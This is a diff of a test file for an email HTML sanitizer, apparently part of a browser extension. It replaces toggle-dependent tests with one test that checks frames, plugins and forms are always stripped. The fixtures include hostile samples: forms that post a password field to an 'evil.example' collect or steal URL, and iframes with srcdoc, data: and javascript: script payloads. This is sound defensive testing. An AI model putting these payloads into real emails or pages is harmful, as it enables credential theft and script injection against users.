@@ -514,53 +514,25 @@ describe('style-block HTML breakout protection', () => {
 });
 
 /**
- * The iframe / object / form rendering toggles are user opt-ins that ship OFF.
- * Even switched ON, email content must not be able to reach a remote frame or
- * hand data to an attacker:
- *   • DOMPurify drops `action` / `method` / `formaction` / `name` / `value`,
- *     so a rendered <form> has nowhere to submit and no field names to leak;
- *   • script-bearing frame URLs (`srcdoc`, `data:`, `javascript:`) are dropped;
- *   • a surviving remote https `src` on <iframe>/<embed> is blocked from
- *     LOADING by the extension-page CSP - `frame-src` falls back to
- *     `default-src 'self'` and `object-src 'none'` covers <embed>/<object>.
- * The last test pins that CSP, because it is the layer doing the blocking for
- * remote frames; reaching one therefore requires breaking BOTH layers.
+ * Frames, plugins and form controls are never rendered from email, including
+ * for people who had switched them on before the switches were removed. The
+ * extension-page CSP stays a second layer against remote frames and objects.
  */
-describe('html-rendering toggles cannot reach a remote frame or a submittable form', () => {
-  const allTagsOn = { ...DEFAULT_HTML_RENDERING_SETTINGS, iframe: true, object: true, form: true };
-
-  async function withAllTagsOn<T>(run: () => T): Promise<T> {
+describe('email content cannot add a frame, a plugin or a form', () => {
+  test('stored opt-ins from older versions are ignored', async () => {
     await initSanitize();
-    await saveHtmlRenderingSettings(allTagsOn);
-    try {
-      return run();
-    } finally {
-      await saveHtmlRenderingSettings({ ...DEFAULT_HTML_RENDERING_SETTINGS });
-    }
-  }
-
-  test('a form from email content keeps no destination and no field names', async () => {
-    const raw =
-      '<form action="https://evil.example/collect" method="post">' +
-      '<input type="password" name="pw" value="secret">' +
-      '<button formaction="https://evil.example/steal">Go</button></form>';
-    const sanitized = await withAllTagsOn(() => sanitizeHtml(raw));
-    expect(sanitized).toContain('<form>');
-    expect(sanitized).not.toMatch(/\b(?:action|formaction|method|name|value)\s*=/i);
-    expect(sanitized).not.toContain('evil.example');
-  });
-
-  test('script-bearing frame URLs are dropped even with iframe rendering on', async () => {
-    const raw =
-      '<iframe srcdoc="<script>alert(1)</script>"></iframe>' +
-      '<iframe src="data:text/html,<script>alert(1)</script>"></iframe>' +
-      '<iframe src="javascript:alert(1)"></iframe>';
-    const sanitized = await withAllTagsOn(() => sanitizeHtml(raw));
-    expect(sanitized).toContain('<iframe>');
-    expect(sanitized).not.toContain('srcdoc');
-    expect(sanitized).not.toContain('data:text/html');
-    expect(sanitized).not.toContain('javascript:');
-    expect(sanitized).not.toContain('alert(1)');
+    await saveHtmlRenderingSettings({
+      ...DEFAULT_HTML_RENDERING_SETTINGS,
+      iframe: true,
+      object: true,
+      form: true,
+    });
+    const sanitized = sanitizeHtml(
+      '<iframe src="https://evil.example"></iframe><object></object><embed>' +
+        '<form action="https://evil.example"><input><select></select><textarea></textarea>' +
+        '<button>Go</button></form>'
+    );
+    expect(sanitized).not.toMatch(/<(?:iframe|object|embed|form|input|select|textarea|button)\b/i);
   });
 
   test('the extension-page CSP still blocks remote frame/object loads', () => {
